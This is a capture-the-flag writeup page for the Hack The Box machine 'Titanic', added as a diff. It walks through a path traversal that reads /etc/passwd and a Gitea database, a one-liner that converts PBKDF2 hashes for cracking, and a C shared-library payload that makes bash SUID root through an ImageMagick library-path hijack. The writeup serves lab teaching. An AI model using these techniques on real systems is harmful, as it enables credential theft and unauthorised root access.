@@ -1,0 +1,183 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Titanic - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Titanic, an easy Hack The Box machine: a Gitea leak, a path traversal that exposes the Gitea database, PBKDF2 cracking, and an ImageMagick AppImage hijack.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Titanic</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-03-29">March 29, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>16 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Flask</span>
+                <span class="writeup-tag">Gitea</span>
+                <span class="writeup-tag">Path Traversal</span>
+                <span class="writeup-tag">PBKDF2</span>
+                <span class="writeup-tag">ImageMagick</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/titanic/titanic.png" alt="Titanic" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>A full port scan shows only two services, SSH and HTTP:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/01.png" alt="Host discovery disabled (-Pn). All addresses will be marked &#x27;up&#x27; and scan times may be slo" width="964" height="453" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/02.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-03-29 09:29 EDT" width="983" height="387" loading="lazy" decoding="async"></figure>
+<p>The web app is a small "Book Your Trip" site for <code>titanic.htb</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/03.png" alt="C @ https:/titanic.htb/" width="270" height="53" loading="lazy" decoding="async"></figure>
+<p>Fingerprinting tells us a lot before we even click around: Werkzeug 3.0.3 on Python 3.10, so this is a Flask application.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/04.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1899" height="738" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/05.png" alt="http://titanic.htb 200 OK Bootstrap4.5.2, CountryRESERVEDZZ, HTML5, HTTPServerWer" width="1870" height="144" loading="lazy" decoding="async"></figure>
+
+<h2 id="app">Poking at the booking form</h2>
+<p>The booking form takes a name, email, phone, date and cabin, and hands back a ticket. Behind the scenes it stores our data as JSON, which we can later retrieve:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/06.png" alt="Book Your Trip 3" width="599" height="597" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/07.png" alt="name: “test, email: test@test.com, phone: 1234567890, date: 1998-02-05, c" width="1244" height="218" loading="lazy" decoding="async"></figure>
+<p>Whenever user input becomes a file or a template, SSTI is worth a try, so we send <code>{{7*7}}</code> as the name. The value comes back untouched, so this path is not evaluating templates. We keep it in mind but move on:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/08.png" alt="name: 7*7, email: “test@test.com, phone: 1234567890, date: 1998-02-@5," width="1261" height="383" loading="lazy" decoding="async"></figure>
+<p>Directory brute force and vhost fuzzing are next. The directory list is a dead end, but the vhost scan finds <code>dev.titanic.htb</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/09.png" alt=") gobuster dir -u http://titanic.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directo" width="1248" height="379" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/10.png" alt="/usr/1lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled a" width="1904" height="329" loading="lazy" decoding="async"></figure>
+
+<h2 id="gitea">The Gitea instance</h2>
+<p><code>dev.titanic.htb</code> is a self-hosted Gitea, version 1.22.1:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/11.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1667" height="839" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/12.png" alt="Powered by Gitea Version: 1.22.1 Page:" width="297" height="54" loading="lazy" decoding="async"></figure>
+<p>It hosts two repositories: a docker-config and the flask-app behind the site. Source code plus a running deployment is usually the fastest way in:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/13.png" alt="developer/docker-config" width="1379" height="253" loading="lazy" decoding="async"></figure>
+<p>The flask-app repo contains real ticket files with customer data, and the <code>app.py</code> source:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/14.png" alt="Code () Issues 11 Pull Requests. © Actions @ Packages  Projects © Releases M wiki A~ A" width="1438" height="616" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/15.png" alt="1 name: Jack Dawson, email: jack.dawsongtitanic.htb, phone: 555-123-4567, da" width="974" height="70" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/16.png" alt="1 name: Rose DeWitt Bukater, email&#x27;: rose.bukater@titanic.htb, phon  date: 20" width="1019" height="37" loading="lazy" decoding="async"></figure>
+<p>Reading <code>app.py</code> shows how tickets are stored on disk:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/17.png" alt="from flask import Flask, request, jsonify, send_file, render_template, redirect, url_for," width="1054" height="934" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/18.png" alt="ines  2396 B  YARL" width="406" height="316" loading="lazy" decoding="async"></figure>
+<p>The docker-config repo confirms the layout: Gitea listens on <code>127.0.0.1:3000</code>, and its data lives under the developer's home directory.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/19.png" alt="container_name: gitea" width="521" height="297" loading="lazy" decoding="async"></figure>
+<p>We can even register our own account and browse the users list, where both <code>developer</code> and <code>administrator</code> are visible:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/20.png" alt="-3 Import bookmarks... JParrot 05  Hack The Box J OSINT Services  Vuln DB J Privacy a" width="1655" height="478" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/21.png" alt="B developer@titanic.htb £ joined on Aug 2, 2024" width="485" height="144" loading="lazy" decoding="async"></figure>
+<p>One more look at the source pins down the interesting route:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/22.png" alt="35" width="667" height="281" loading="lazy" decoding="async"></figure>
+
+<h2 id="lfi">Path traversal in /download</h2>
+<p>The download endpoint takes a ticket name from the query string, joins it to a <code>tickets/</code> directory and serves the file. There is no validation on the parameter at all, so the directory boundary is only decorative:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/23.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1333" height="345" loading="lazy" decoding="async"></figure>
+<p>A <code>../</code> chain reaches <code>/etc/passwd</code> without complaint:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/24.png" alt=":daemon:/usr/sbin:/usr/sbin/nologin" width="1026" height="869" loading="lazy" decoding="async"></figure>
+<p>Reading the developer's SSH key fails, so maybe there is no key there - but the traversal itself works:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/25.png" alt="-8 Import bookmarks... (JParrot 0S  Hack The Box J OSINT Services  Vuln DB (3 Privacy" width="762" height="225" loading="lazy" decoding="async"></figure>
+<p>Instead of guessing file paths, we fuzz for interesting ones:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/26.png" alt="/usr/1lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled a" width="1895" height="785" loading="lazy" decoding="async"></figure>
+<p>Then we remember where Gitea keeps its data. Its documentation says the SQLite database lands in the app data path, and the docker-compose showed us where that is:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/27.png" alt="PATH in database section of app.ini" width="460" height="133" loading="lazy" decoding="async"></figure>
+<p>So the full path is <code>/home/developer/gitea/data/gitea/gitea.db</code>, and the LFI hands it to us:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/28.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1206" height="317" loading="lazy" decoding="async"></figure>
+<p>We open the database and look at the schema:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/29.png" alt="~ 1 sqlite3 gitea.db;" width="319" height="87" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/30.png" alt="sqlite .tables" width="229" height="45" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/31.png" alt="CREATE TABLE ‘user’ (&#x27;id’ INTEGER PRIMARY KEY AUTOINCREMENT NOT NULL, ‘lower_name&#x27; TEXT NO" width="1863" height="356" loading="lazy" decoding="async"></figure>
+<p>The <code>user</code> table has what we want, and the <code>passwd</code> column tells us the algorithm in the next field: <code>pbkdf2$50000$50</code>, i.e. PBKDF2-HMAC-SHA256 with 50,000 iterations:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/32.png" alt="70a5bdec1a5d23caad9030172cdcabdc  2d149e5bd1b20c F31db3e3c6a28FcIb en-US   1722595" width="1876" height="429" loading="lazy" decoding="async"></figure>
+<p>Those are the hashes. hashcat can handle PBKDF2-HMAC-SHA256 in several modes, depending on how the source application encoded it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/33.png" alt="20200  Python passlib pbkdf2-sha512" width="386" height="70" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/34.png" alt="ce6f07fc9b557bc070fa7bef76a0d15  8bf3e3452b78544F8beeda00d6936d34  en-US   1722595646" width="1864" height="67" loading="lazy" decoding="async"></figure>
+<p>The catch is the format: Gitea stores the digest and salt as hex, but hashcat expects base64. This one-liner rewrites the rows into the mode 10900 format:</p>
+<pre data-language="bash"><code>sqlite3 gitea.db "select passwd,salt,name from user" | while read data; do digest=$(echo "$data" | cut -d'|' -f1 | xxd -r -p | base64); salt=$(echo "$data" | cut -d'|' -f2 | xxd -r -p | base64); name=$(echo $data | cut -d'|' -f 3); echo "${name}:sha256:50000:${salt}:${digest}"; done | tee gitea.hashes</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/35.png" alt="sqlite3 gitea.db select passwd,salt,name from user  while read data; do digest=$(echo" width="1897" height="202" loading="lazy" decoding="async"></figure>
+<p>We keep just the <code>developer</code> line and let hashcat run against rockyou:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/36.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, None+Asserts, RELOC, SPIR, LLVM 15.0.6, SLEE" width="1528" height="376" loading="lazy" decoding="async"></figure>
+<p>Auto-detect lands on mode 10900, PBKDF2-HMAC-SHA256:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/37.png" alt="The following mode was auto-detected as the only one matching your input hash:" width="1356" height="265" loading="lazy" decoding="async"></figure>
+<p>The password is a plain date, and we are in over SSH as <code>developer</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/38.png" alt="developer@titanic:~§ whoami" width="376" height="93" loading="lazy" decoding="async"></figure>
+
+<h2 id="privesc">Root through ImageMagick</h2>
+<p>linpeas is the quickest way to spot a scheduled job running as root, and it flags a script in <code>/opt/scripts</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/39.png" alt="2025-02-03+17:11:30.8632630370 /opt/scripts/identify_images.sh" width="674" height="53" loading="lazy" decoding="async"></figure>
+<p>The script is root-owned and executable:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/40.png" alt="-rwxr-xr-x 1 root root 167 Feb 3 17:11 /opt/scripts/identify_images.sh" width="770" height="90" loading="lazy" decoding="async"></figure>
+<p>Reading it explains everything: every so often, as root, it changes into <code>/opt/app/static/assets/images</code> and runs <code>magick identify</code> over the images there.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/41.png" alt="find /opt/app/static/assets/images/ -type f -name *.jpg  xargs /usr/bin/magick identify" width="1115" height="125" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/42.png" alt="developer@titanic:/opt/scripts$ cat identify_images.sh" width="1193" height="462" loading="lazy" decoding="async"></figure>
+<p>The installed ImageMagick is <strong>7.1.1-35</strong>, which ships as an AppImage. That version has a known quirk: if <code>MAGICK_CONFIGURE_PATH</code> and <code>LD_LIBRARY_PATH</code> are unset, AppRun builds them with an empty entry, and an empty entry in a library path means "current working directory". So ImageMagick will happily load a shared library from wherever it was started - and the script just <code>cd</code>'d into a directory we can write to.</p>
+<p>We compile a shared object with a constructor that runs our command:</p>
+<pre data-language="c"><code>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+
+__attribute__((constructor)) void init(){
+    system("chmod u+s /bin/bash");
+    exit(0);
+}</code></pre>
+<p>The library has to sit in the working directory of the script, so we drop it in <code>/opt/app/static/assets/images</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/43.png" alt="gcc ~x ¢ -shared ~fPIC -o ./libxcb.so.1 -  EOF" width="672" height="274" loading="lazy" decoding="async"></figure>
+<p>The next time the cron job fires, ImageMagick loads it as root and our command runs:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/44.png" alt="find /opt/app/static/assets/images/ -type f -name *.jpg  xargs /usr/bin/magick identify" width="1122" height="134" loading="lazy" decoding="async"></figure>
+<p>A few seconds later, bash is SUID and <code>bash -p</code> gives us root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/titanic/45.png" alt="-rwsr-xr-x 1 root root 1396520 Mar 14 2024 /bin/bash" width="881" height="131" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Why that library gets loaded</h2>
+<p>The AppImage launcher sets its paths like this:</p>
+<pre data-language="bash"><code>export MAGICK_CONFIGURE_PATH=$(readlink -f "$HERE/usr/lib/ImageMagick-7.0.9/config-Q16"):...:$MAGICK_CONFIGURE_PATH
+export LD_LIBRARY_PATH=$(readlink -f "$HERE/usr/lib"):$LD_LIBRARY_PATH
+export LD_LIBRARY_PATH=${HERE}/usr/lib/ImageMagick-7.0.9/modules-Q16HDRI/coders:$LD_LIBRARY_PATH</code></pre>
+<p>The version in the path is hardcoded to 7.0.9. When that directory does not exist, <code>readlink -f</code> returns an empty string, and if the variables were unset to begin with, the result starts with or ends in <code>:</code> - an empty path element. The dynamic loader and ImageMagick both read an empty element as the current directory. That is the whole bug: a privileged process resolves its own libraries and config from a directory the attacker controls.</p>
+
+        </div>
+  </article>
+</body>
+</html>
